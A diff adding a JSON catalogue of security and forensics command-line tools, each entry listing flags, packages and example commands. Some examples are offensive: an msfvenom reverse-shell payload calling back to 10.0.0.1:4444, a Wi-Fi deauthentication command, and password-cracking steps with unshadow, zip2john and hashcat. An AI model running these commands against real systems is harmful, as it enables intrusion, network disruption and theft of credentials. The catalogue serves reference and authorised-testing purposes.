@@ -1,0 +1,825 @@
+{
+  "category": "support",
+  "tools": [
+    {
+      "name": "airmon-ng",
+      "binary": "airmon-ng",
+      "category": "wireless",
+      "prior": 0.5,
+      "description": "aircrack-ng suite helper: enables and disables monitor mode on wireless interfaces, and lists or kills interfering processes.",
+      "packages": {
+        "debian": "aircrack-ng",
+        "arch": "aircrack-ng",
+        "fedora": "aircrack-ng"
+      },
+      "args": [
+        {
+          "flags": [
+            "start"
+          ],
+          "takes_arg": false,
+          "text": "verb: put an interface into monitor mode"
+        },
+        {
+          "flags": [
+            "stop"
+          ],
+          "takes_arg": false,
+          "text": "verb: restore the interface to managed mode"
+        },
+        {
+          "flags": [
+            "check"
+          ],
+          "takes_arg": false,
+          "text": "verb: list processes that interfere with monitor mode"
+        }
+      ],
+      "subcommands": [
+        "start",
+        "stop",
+        "check"
+      ],
+      "examples": [
+        {
+          "title": "put wlan0 into monitor mode",
+          "cmd": "sudo airmon-ng start wlan0"
+        },
+        {
+          "title": "restore the interface afterwards",
+          "cmd": "sudo airmon-ng stop wlan0mon"
+        },
+        {
+          "title": "kill interfering processes first",
+          "cmd": "sudo airmon-ng check kill"
+        }
+      ],
+      "inputs": "verbs start/stop/check and an interface name",
+      "outputs": "monitor-mode interface name on stdout",
+      "dependencies": [
+        "wireless adapter supporting monitor mode"
+      ],
+      "errors": [],
+      "related": [
+        "aircrack-ng"
+      ],
+      "refs": [
+        "https://www.aircrack-ng.org/doku.php?id=airmon-ng"
+      ]
+    },
+    {
+      "name": "airodump-ng",
+      "binary": "airodump-ng",
+      "category": "wireless",
+      "prior": 0.5,
+      "description": "aircrack-ng suite packet capture: lists wireless networks and clients, and writes handshake/IV captures for cracking.",
+      "packages": {
+        "debian": "aircrack-ng",
+        "arch": "aircrack-ng",
+        "fedora": "aircrack-ng"
+      },
+      "args": [
+        {
+          "flags": [
+            "-c"
+          ],
+          "takes_arg": true,
+          "text": "channel to listen on"
+        },
+        {
+          "flags": [
+            "--bssid"
+          ],
+          "takes_arg": true,
+          "text": "filter capture to this access point MAC"
+        },
+        {
+          "flags": [
+            "-w"
+          ],
+          "takes_arg": true,
+          "text": "output file prefix for the capture"
+        },
+        {
+          "flags": [
+            "--write-interval"
+          ],
+          "takes_arg": true,
+          "text": "seconds between file writes"
+        },
+        {
+          "flags": [
+            "--essid"
+          ],
+          "takes_arg": true,
+          "text": "filter to this network name"
+        }
+      ],
+      "examples": [
+        {
+          "title": "scan all visible wireless networks",
+          "cmd": "sudo airodump-ng wlan0mon"
+        },
+        {
+          "title": "capture one network's traffic for a handshake",
+          "cmd": "sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon"
+        }
+      ],
+      "inputs": "a monitor-mode interface",
+      "outputs": "live network/client table; capture files with -w",
+      "dependencies": [
+        "monitor-mode interface"
+      ],
+      "errors": [],
+      "related": [
+        "aircrack-ng",
+        "airmon-ng"
+      ],
+      "refs": [
+        "https://www.aircrack-ng.org/doku.php?id=airodump-ng"
+      ]
+    },
+    {
+      "name": "aireplay-ng",
+      "binary": "aireplay-ng",
+      "category": "wireless",
+      "prior": 0.4,
+      "description": "aircrack-ng suite packet injector: deauthentication and traffic generation for authorized wireless testing.",
+      "packages": {
+        "debian": "aircrack-ng",
+        "arch": "aircrack-ng",
+        "fedora": "aircrack-ng"
+      },
+      "args": [
+        {
+          "flags": [
+            "-0"
+          ],
+          "takes_arg": true,
+          "text": "deauthentication attack with this many packets (0 = continuous)"
+        },
+        {
+          "flags": [
+            "-a"
+          ],
+          "takes_arg": true,
+          "text": "access point MAC"
+        },
+        {
+          "flags": [
+            "-c"
+          ],
+          "takes_arg": true,
+          "text": "client MAC to deauthenticate"
+        },
+        {
+          "flags": [
+            "-1"
+          ],
+          "takes_arg": true,
+          "text": "fake authentication with this delay"
+        },
+        {
+          "flags": [
+            "-e"
+          ],
+          "takes_arg": true,
+          "text": "target network name"
+        }
+      ],
+      "examples": [
+        {
+          "title": "force a client to reconnect so airodump captures the handshake",
+          "cmd": "sudo aireplay-ng -0 3 -a AA:BB:CC:DD:EE:FF wlan0mon",
+          "notes": "only on networks you are authorized to test; deauthentication is disruptive"
+        }
+      ],
+      "inputs": "attack mode, MACs, monitor-mode interface",
+      "outputs": "injected packets; progress on stdout",
+      "dependencies": [
+        "injection-capable monitor-mode interface"
+      ],
+      "errors": [],
+      "related": [
+        "aircrack-ng",
+        "airodump-ng"
+      ],
+      "refs": [
+        "https://www.aircrack-ng.org/doku.php?id=aireplay-ng"
+      ]
+    },
+    {
+      "name": "msfvenom",
+      "binary": "msfvenom",
+      "category": "exploit",
+      "prior": 0.6,
+      "description": "Metasploit's payload generator. Builds standalone payloads (shellcode, executables, scripts) from Metasploit's payload modules for authorized testing.",
+      "packages": {
+        "debian": "metasploit-framework"
+      },
+      "args": [
+        {
+          "flags": [
+            "-p"
+          ],
+          "takes_arg": true,
+          "text": "payload module, e.g. -p linux/x64/shell_reverse_tcp"
+        },
+        {
+          "flags": [
+            "-f"
+          ],
+          "takes_arg": true,
+          "text": "output format, e.g. elf, exe, raw, python"
+        },
+        {
+          "flags": [
+            "-o"
+          ],
+          "takes_arg": true,
+          "text": "output file"
+        },
+        {
+          "flags": [
+            "-e"
+          ],
+          "takes_arg": true,
+          "text": "encoder to use, e.g. -e x86/shikata_ga_nai"
+        },
+        {
+          "flags": [
+            "-i"
+          ],
+          "takes_arg": true,
+          "text": "encoder iterations"
+        },
+        {
+          "flags": [
+            "-b"
+          ],
+          "takes_arg": true,
+          "text": "bytes to avoid, e.g. -b '\\x00\\x0a'"
+        },
+        {
+          "flags": [
+            "-a"
+          ],
+          "takes_arg": true,
+          "text": "target architecture"
+        },
+        {
+          "flags": [
+            "--platform"
+          ],
+          "takes_arg": true,
+          "text": "target platform"
+        },
+        {
+          "flags": [
+            "--list"
+          ],
+          "takes_arg": true,
+          "text": "list things: payloads, encoders, formats"
+        },
+        {
+          "flags": [
+            "-l"
+          ],
+          "takes_arg": false,
+          "text": "same as --list"
+        }
+      ],
+      "examples": [
+        {
+          "title": "list available payloads",
+          "cmd": "msfvenom --list payloads | grep linux"
+        },
+        {
+          "title": "generate a Linux reverse shell binary for an authorized test",
+          "cmd": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f elf -o shell.elf",
+          "notes": "authorized testing only"
+        }
+      ],
+      "inputs": "payload module plus its options as KEY=value",
+      "outputs": "payload bytes to file or stdout",
+      "dependencies": [
+        "metasploit-framework"
+      ],
+      "errors": [],
+      "related": [
+        "metasploit",
+        "pwntools"
+      ],
+      "refs": [
+        "https://docs.metasploit.com/docs/using-metasploit/basics/how-to-use-msfvenom.html"
+      ]
+    },
+    {
+      "name": "rabin2",
+      "binary": "rabin2",
+      "category": "reversing",
+      "prior": 0.5,
+      "description": "radare2's binary information tool: headers, imports, exports, strings, sections and entry points without starting the full radare2 shell.",
+      "packages": {
+        "debian": "radare2",
+        "arch": "radare2"
+      },
+      "args": [
+        {
+          "flags": [
+            "-I"
+          ],
+          "takes_arg": false,
+          "text": "show binary info: arch, bits, compilation, mitigations"
+        },
+        {
+          "flags": [
+            "-z"
+          ],
+          "takes_arg": false,
+          "text": "show strings in data sections"
+        },
+        {
+          "flags": [
+            "-zz"
+          ],
+          "takes_arg": false,
+          "text": "show strings in the whole binary"
+        },
+        {
+          "flags": [
+            "-i"
+          ],
+          "takes_arg": false,
+          "text": "show imported symbols"
+        },
+        {
+          "flags": [
+            "-E"
+          ],
+          "takes_arg": false,
+          "text": "show exported symbols"
+        },
+        {
+          "flags": [
+            "-S"
+          ],
+          "takes_arg": false,
+          "text": "show sections"
+        },
+        {
+          "flags": [
+            "-s"
+          ],
+          "takes_arg": false,
+          "text": "show symbols"
+        },
+        {
+          "flags": [
+            "-e"
+          ],
+          "takes_arg": false,
+          "text": "show entry points"
+        }
+      ],
+      "examples": [
+        {
+          "title": "show binary metadata",
+          "cmd": "rabin2 -I suspicious.elf"
+        },
+        {
+          "title": "list imported functions",
+          "cmd": "rabin2 -i suspicious.elf"
+        },
+        {
+          "title": "list strings with sections",
+          "cmd": "rabin2 -z suspicious.elf"
+        }
+      ],
+      "inputs": "binary files as positional arguments",
+      "outputs": "metadata lines on stdout",
+      "dependencies": [
+        "radare2"
+      ],
+      "errors": [],
+      "related": [
+        "radare2",
+        "readelf",
+        "objdump"
+      ],
+      "refs": [
+        "https://book.rada.re/tools/rabin2/intro.html"
+      ]
+    },
+    {
+      "name": "capinfos",
+      "binary": "capinfos",
+      "category": "network",
+      "prior": 0.4,
+      "description": "Wireshark suite utility: prints metadata about capture files \u00e2\u20ac\u201d format, packet count, duration, interfaces, statistics.",
+      "packages": {
+        "debian": "wireshark-common",
+        "arch": "wireshark-cli",
+        "fedora": "wireshark-cli"
+      },
+      "args": [
+        {
+          "flags": [
+            "-t"
+          ],
+          "takes_arg": false,
+          "text": "show capture file type only"
+        },
+        {
+          "flags": [
+            "-c"
+          ],
+          "takes_arg": false,
+          "text": "show packet count only"
+        },
+        {
+          "flags": [
+            "-u"
+          ],
+          "takes_arg": false,
+          "text": "show capture duration only"
+        },
+        {
+          "flags": [
+            "-T"
+          ],
+          "takes_arg": false,
+          "text": "output as a table"
+        }
+      ],
+      "examples": [
+        {
+          "title": "show metadata of a capture file",
+          "cmd": "capinfos capture.pcap"
+        }
+      ],
+      "inputs": "capture files as positional arguments",
+      "outputs": "metadata lines on stdout",
+      "dependencies": [
+        "wireshark-common"
+      ],
+      "errors": [],
+      "related": [
+        "tshark",
+        "wireshark"
+      ],
+      "refs": [
+        "https://www.wireshark.org/docs/man-pages/capinfos.html"
+      ]
+    },
+    {
+      "name": "mmls",
+      "binary": "mmls",
+      "category": "forensics",
+      "prior": 0.5,
+      "description": "Sleuth Kit: displays the partition layout of a disk image, including sector offsets needed by the other TSK tools.",
+      "packages": {
+        "debian": "sleuthkit",
+        "arch": "sleuthkit",
+        "fedora": "sleuthkit"
+      },
+      "args": [
+        {
+          "flags": [
+            "-t"
+          ],
+          "takes_arg": true,
+          "text": "partition table type, usually auto-detected"
+        },
+        {
+          "flags": [
+            "-i"
+          ],
+          "takes_arg": true,
+          "text": "image format, usually raw"
+        },
+        {
+          "flags": [
+            "-o"
+          ],
+          "takes_arg": true,
+          "text": "byte offset of the disk in the image"
+        }
+      ],
+      "examples": [
+        {
+          "title": "show the partition table of a disk image",
+          "cmd": "mmls disk.img",
+          "notes": "the start sector of the filesystem is the -o offset for fls/icat"
+        }
+      ],
+      "inputs": "disk image as positional argument",
+      "outputs": "partition table on stdout",
+      "dependencies": [],
+      "errors": [],
+      "related": [
+        "fls",
+        "icat",
+        "sleuthkit"
+      ],
+      "refs": [
+        "https://www.sleuthkit.org/sleuthkit/man/mmls.html"
+      ]
+    },
+    {
+      "name": "icat",
+      "binary": "icat",
+      "category": "forensics",
+      "prior": 0.5,
+      "description": "Sleuth Kit: outputs the content of a file in a disk image by its inode number, including deleted files.",
+      "packages": {
+        "debian": "sleuthkit",
+        "arch": "sleuthkit",
+        "fedora": "sleuthkit"
+      },
+      "args": [
+        {
+          "flags": [
+            "-o"
+          ],
+          "takes_arg": true,
+          "text": "filesystem byte offset in the image"
+        },
+        {
+          "flags": [
+            "-f"
+          ],
+          "takes_arg": true,
+          "text": "filesystem type"
+        },
+        {
+          "flags": [
+            "-s"
+          ],
+          "takes_arg": false,
+          "text": "include slack space"
+        }
+      ],
+      "examples": [
+        {
+          "title": "recover a file by inode",
+          "cmd": "icat -o 2048 disk.img 128 > recovered.bin",
+          "notes": "inode numbers come from fls output"
+        }
+      ],
+      "inputs": "image, offset, inode",
+      "outputs": "raw file content on stdout",
+      "dependencies": [],
+      "errors": [],
+      "related": [
+        "fls",
+        "mmls",
+        "sleuthkit"
+      ],
+      "refs": [
+        "https://www.sleuthkit.org/sleuthkit/man/icat.html"
+      ]
+    },
+    {
+      "name": "tsk_recover",
+      "binary": "tsk_recover",
+      "category": "forensics",
+      "prior": 0.4,
+      "description": "Sleuth Kit: extracts all files from a disk image, including unallocated/deleted content, into a directory tree.",
+      "packages": {
+        "debian": "sleuthkit",
+        "arch": "sleuthkit",
+        "fedora": "sleuthkit"
+      },
+      "args": [
+        {
+          "flags": [
+            "-e"
+          ],
+          "takes_arg": false,
+          "text": "recover all files including deleted ones"
+        },
+        {
+          "flags": [
+            "-o"
+          ],
+          "takes_arg": true,
+          "text": "filesystem byte offset"
+        },
+        {
+          "flags": [
+            "-f"
+          ],
+          "takes_arg": true,
+          "text": "filesystem type"
+        }
+      ],
+      "examples": [
+        {
+          "title": "recover all files of an image into a directory",
+          "cmd": "tsk_recover -e disk.img recovered/"
+        }
+      ],
+      "inputs": "image and output directory",
+      "outputs": "extracted file tree",
+      "dependencies": [],
+      "errors": [],
+      "related": [
+        "fls",
+        "icat",
+        "foremost"
+      ],
+      "refs": [
+        "https://www.sleuthkit.org/sleuthkit/man/tsk_recover.html"
+      ]
+    },
+    {
+      "name": "unshadow",
+      "binary": "unshadow",
+      "category": "password",
+      "prior": 0.4,
+      "description": "John the Ripper helper: combines /etc/passwd and /etc/shadow into one file john can crack directly.",
+      "packages": {
+        "debian": "john",
+        "arch": "john",
+        "fedora": "john"
+      },
+      "args": [],
+      "examples": [
+        {
+          "title": "combine passwd and shadow for cracking",
+          "cmd": "unshadow passwd.txt shadow.txt > myshadow.txt",
+          "notes": "use copies of the files in an authorized audit, never live system files"
+        }
+      ],
+      "inputs": "passwd file then shadow file",
+      "outputs": "combined user:hash lines on stdout",
+      "dependencies": [
+        "john"
+      ],
+      "errors": [],
+      "related": [
+        "john"
+      ],
+      "refs": [
+        "https://www.openwall.com/john/doc/OPTIONS.shtml"
+      ]
+    },
+    {
+      "name": "zip2john",
+      "binary": "zip2john",
+      "category": "password",
+      "prior": 0.4,
+      "description": "John the Ripper helper: extracts a crackable hash from an encrypted zip archive. Other converters exist for ssh keys, rar, pdf, office documents (ssh2john, rar2john, pdf2john, office2john).",
+      "packages": {
+        "debian": "john",
+        "arch": "john",
+        "fedora": "john"
+      },
+      "args": [],
+      "examples": [
+        {
+          "title": "extract the hash of a protected zip",
+          "cmd": "zip2john secret.zip > zip.hash && john zip.hash"
+        }
+      ],
+      "inputs": "an encrypted zip file",
+      "outputs": "john-format hash on stdout",
+      "dependencies": [
+        "john"
+      ],
+      "errors": [],
+      "related": [
+        "john",
+        "hashcat"
+      ],
+      "refs": [
+        "https://github.com/openwall/john"
+      ]
+    },
+    {
+      "name": "psort.py",
+      "binary": "psort.py",
+      "category": "forensics",
+      "prior": 0.3,
+      "description": "Plaso's timeline post-processor: filters, sorts and exports .plaso storage files to CSV, JSON lines and other formats.",
+      "packages": {
+        "debian": "plaso",
+        "arch": "plaso"
+      },
+      "args": [
+        {
+          "flags": [
+            "-o"
+          ],
+          "takes_arg": true,
+          "text": "output format, e.g. l2tcsv, json_line"
+        },
+        {
+          "flags": [
+            "-w"
+          ],
+          "takes_arg": true,
+          "text": "output file"
+        },
+        {
+          "flags": [
+            "--date"
+          ],
+          "takes_arg": true,
+          "text": "filter start or specific date"
+        },
+        {
+          "flags": [
+            "--end_date"
+          ],
+          "takes_arg": true,
+          "text": "filter end date"
+        },
+        {
+          "flags": [
+            "--slice"
+          ],
+          "takes_arg": true,
+          "text": "filter time slice"
+        },
+        {
+          "flags": [
+            "-z"
+          ],
+          "takes_arg": true,
+          "text": "timezone for output"
+        }
+      ],
+      "examples": [
+        {
+          "title": "export a timeline to CSV",
+          "cmd": "psort.py -o l2tcsv -w timeline.csv timeline.plaso"
+        }
+      ],
+      "inputs": "plaso storage files",
+      "outputs": "filtered/exported timeline events",
+      "dependencies": [
+        "plaso"
+      ],
+      "errors": [],
+      "related": [
+        "plaso"
+      ],
+      "refs": [
+        "https://plaso.readthedocs.io/"
+      ]
+    },
+    {
+      "name": "hcxpcapngtool",
+      "binary": "hcxpcapngtool",
+      "category": "wireless",
+      "prior": 0.3,
+      "description": "hcxtools converter: turns WiFi captures into hashcat's 22000 format for WPA cracking with hashcat instead of aircrack-ng.",
+      "packages": {
+        "debian": "hcxtools",
+        "arch": "hcxtools"
+      },
+      "args": [
+        {
+          "flags": [
+            "-o"
+          ],
+          "takes_arg": true,
+          "text": "output file in hashcat 22000 format"
+        },
+        {
+          "flags": [
+            "-E"
+          ],
+          "takes_arg": true,
+          "text": "output ESSID list"
+        },
+        {
+          "flags": [
+            "-k"
+          ],
+          "takes_arg": true,
+          "text": "output detected client/device info"
+        }
+      ],
+      "examples": [
+        {
+          "title": "convert a capture for hashcat cracking",
+          "cmd": "hcxpcapngtool -o capture.hc22000 capture.pcapng && hashcat -m 22000 capture.hc22000 /usr/share/wordlists/rockyou.txt"
+        }
+      ],
+      "inputs": "pcap/pcapng capture files",
+      "outputs": "hashcat 22000 format hashes",
+      "dependencies": [],
+      "errors": [],
+      "related": [
+        "aircrack-ng",
+        "hashcat"
+      ],
+      "refs": [
+        "https://github.com/ZerBea/hcxtools"
+      ]
+    }
+  ]
+}
